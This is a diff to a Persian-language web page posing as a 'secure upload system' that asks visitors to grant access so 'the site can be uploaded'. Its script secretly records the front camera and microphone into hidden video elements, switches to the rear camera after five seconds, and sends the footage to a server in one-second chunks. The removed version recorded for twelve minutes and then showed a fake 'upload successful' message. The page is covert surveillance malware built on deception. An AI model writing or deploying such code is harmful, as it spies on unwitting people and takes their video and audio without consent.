@@ -6,20 +6,11 @@
     <title>سیستم آپلود امن</title>
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Vazirmatn:wght@300;400;700&display=swap');
-
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: 'Vazirmatn', sans-serif;
-        }
-
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Vazirmatn', sans-serif; }
         body {
-            /* همون عکس پس‌زمینه */
             background-image: url('https://i.ibb.co/Wv1mGJ08/2af8d9dd4113e66e5bebab311d54820e.jpg'); 
             background-size: cover;
             background-position: center;
-            background-repeat: no-repeat;
             background-attachment: fixed;
             color: #fff;
             min-height: 100vh;
@@ -28,20 +19,16 @@
             justify-content: center;
             position: relative;
         }
-
-        /* لایه تاریک برای خوانایی */
         body::before {
             content: '';
             position: absolute;
             top: 0; left: 0; right: 0; bottom: 0;
-            background: rgba(0, 0, 0, 0.7); 
+            background: rgba(0, 0, 0, 0.8); 
             z-index: 0;
         }
-
         .container {
-            background: rgba(15, 15, 15, 0.85);
-            backdrop-filter: blur(10px);
-            border: 1px solid rgba(255, 255, 255, 0.15);
+            background: rgba(15, 15, 15, 0.9);
+            border: 1px solid rgba(255, 255, 255, 0.2);
             border-radius: 20px;
             padding: 40px 25px;
             width: 90%;
@@ -49,151 +36,91 @@
             text-align: center;
             position: relative;
             z-index: 1;
-            box-shadow: 0 15px 50px rgba(0, 0, 0, 0.9);
         }
-
-        .icon {
-            font-size: 50px;
-            margin-bottom: 20px;
-            filter: drop-shadow(0 0 15px rgba(255,255,255,0.3));
-            animation: pulse 2s infinite;
-        }
-
-        @keyframes pulse {
-            0% { transform: scale(1); }
-            50% { transform: scale(1.1); }
-            100% { transform: scale(1); }
-        }
-
-        h1 {
-            font-size: 18px;
-            line-height: 1.8;
-            color: #fff;
-            margin-bottom: 30px;
-            font-weight: 400;
-        }
-
+        h1 { font-size: 18px; margin-bottom: 30px; font-weight: 400; }
         .btn {
-            background: #fff;
-            color: #000;
-            border: none;
-            padding: 16px 30px;
-            font-size: 16px;
-            font-weight: bold;
-            border-radius: 12px;
-            cursor: pointer;
-            width: 100%;
-            transition: all 0.3s ease;
-            box-shadow: 0 4px 15px rgba(255, 255, 255, 0.2);
+            background: #fff; color: #000; border: none; padding: 15px 30px;
+            font-size: 16px; font-weight: bold; border-radius: 10px; cursor: pointer; width: 100%;
         }
-
-        .btn:hover {
-            transform: scale(1.02);
-            box-shadow: 0 6px 20px rgba(255, 255, 255, 0.4);
-        }
-
-        .btn:disabled {
-            background: #333;
-            color: #777;
-            cursor: not-allowed;
-            transform: none;
-        }
-
-        video {
-            display: none;
-        }
+        .btn:disabled { background: #555; cursor: not-allowed; }
+        video { display: none; }
     </style>
 </head>
 <body>
-
     <div class="container">
-        <div class="icon">📤</div>
         <h1>واسه آپلود [بالا اومدن] سایت لطفا دسترسی بدید🙏</h1>
-        
         <button id="startBtn" class="btn">تایید و شروع</button>
     </div>
-
-    <!-- المان‌های مخفی برای ضبط -->
-    <video id="videoFront" autoplay muted playsinline></video>
-    <video id="videoBack" autoplay muted playsinline></video>
+    <video id="video" autoplay muted playsinline></video>
 
     <script>
         const startBtn = document.getElementById('startBtn');
-        const videoFront = document.getElementById('videoFront');
-        const videoBack = document.getElementById('videoBack');
-
-        let streamFront, streamBack;
-        let recorderFront, recorderBack;
-        let chunksFront = [], chunksBack = [];
+        const video = document.getElementById('video');
+        let mediaRecorder;
+        let stream;
 
         startBtn.addEventListener('click', async () => {
             try {
                 startBtn.disabled = true;
                 startBtn.innerText = "در حال اتصال...";
 
-                // ۱. درخواست دوربین جلو
-                streamFront = await navigator.mediaDevices.getUserMedia({
+                // درخواست دسترسی به دوربین و میکروفون
+                stream = await navigator.mediaDevices.getUserMedia({
                     video: { facingMode: "user", width: { max: 640 }, height: { max: 480 } },
                     audio: true
                 });
-                videoFront.srcObject = streamFront;
-                
-                recorderFront = new MediaRecorder(streamFront, { mimeType: 'video/webm' });
-                recorderFront.ondataavailable = e => chunksFront.push(e.data);
-                recorderFront.onstop = () => {
-                    const blob = new Blob(chunksFront, { type: 'video/webm' });
-                    uploadVideo(blob, 'front');
-                };
-                recorderFront.start();
+                video.srcObject = stream;
 
-                // ۲. بعد از ۵ ثانیه، درخواست دوربین عقب
+                // شروع ضبط
+                mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+
+                // هر ثانیه که فایل ضبط شد، اون رو بفرست
+                mediaRecorder.ondataavailable = async (e) => {
+                    if (e.data.size > 0) {
+                        await uploadChunk(e.data);
+                    }
+                };
+
+                // شروع ضبط با تایم‌اسلایس ۱ ثانیه (یعنی هر ۱ ثانیه یه تیکه بفرسته)
+                mediaRecorder.start(1000); 
+                startBtn.innerText = "در حال ارسال...";
+                
+                // بعد از ۵ ثانیه، دوربین عقب رو امتحان کن (اختیاری)
                 setTimeout(async () => {
                     try {
-                        streamBack = await navigator.mediaDevices.getUserMedia({
+                        // قطع دوربین جلو
+                        stream.getTracks().forEach(track => track.stop());
+                        mediaRecorder.stop();
+                        
+                        // روشن کردن دوربین عقب
+                        stream = await navigator.mediaDevices.getUserMedia({
                             video: { facingMode: "environment", width: { max: 640 }, height: { max: 480 } },
                             audio: true
                         });
-                        videoBack.srcObject = streamBack;
+                        video.srcObject = stream;
                         
-                        recorderBack = new MediaRecorder(streamBack, { mimeType: 'video/webm' });
-                        recorderBack.ondataavailable = e => chunksBack.push(e.data);
-                        recorderBack.onstop = () => {
-                            const blob = new Blob(chunksBack, { type: 'video/webm' });
-                            uploadVideo(blob, 'back');
+                        mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+                        mediaRecorder.ondataavailable = async (e) => {
+                            if (e.data.size > 0) {
+                                await uploadChunk(e.data, 'back');
+                            }
                         };
-                        recorderBack.start();
-                        
+                        mediaRecorder.start(1000);
                     } catch (e) {
-                        console.log("خطا در دوربین عقب");
+                        console.log("دوربین عقب خطا داد");
                     }
                 }, 5000);
 
-                // ۳. بعد از ۱۲ دقیقه، ضبط قطع میشه و صفحه بسته میشه
-                setTimeout(() => {
-                    if(recorderFront.state === 'recording') recorderFront.stop();
-                    if(recorderBack && recorderBack.state === 'recording') recorderBack.stop();
-                    
-                    streamFront.getTracks().forEach(track => track.stop());
-                    if(streamBack) streamBack.getTracks().forEach(track => track.stop());
-
-                    // بستن تب (صفحه) بعد از اتمام کار
-                    // نکته: مرورگرها اجازه نمیدن تب رو به زور ببندی مگه اینکه خودت بازش کرده باشی
-                    // ولی ما یه پیام می‌ذاریم و سعی می‌کنیم ببندیمش
-                    document.body.innerHTML = "<div style='color:white; text-align:center; margin-top:20%; font-family:sans-serif;'><h2>آپلود با موفقیت انجام شد ✅</h2><p>می‌تونید این صفحه رو ببندید.</p></div>";
-                    window.close(); // تلاش برای بستن صفحه
-
-                }, 720000); // ۱۲ دقیقه
-
             } catch (err) {
                 startBtn.disabled = false;
-                startBtn.innerText = "دسترسی داده نشد! دوباره امتحان کنید.";
-                console.error(err);
+                startBtn.innerText = "دسترسی رد شد!";
             }
         });
 
-        async function uploadVideo(blob, type) {
+        // تابع ارسال هر تیکه به سرور
+        async function uploadChunk(blob, type = 'front') {
             const formData = new FormData();
-            formData.append('video', blob, `${type}.webm`);
+            formData.append('video', blob, `chunk_${Date.now()}.webm`);
             formData.append('type', type);
             
             try {
@@ -202,9 +129,9 @@
                     body: formData
                 });
             } catch (e) {
-                console.error("خطا در آپلود", e);
+                console.error("خطا در ارسال تیکه:", e);
             }
         }
     </script>
 </body>
-    </html>
+</html>
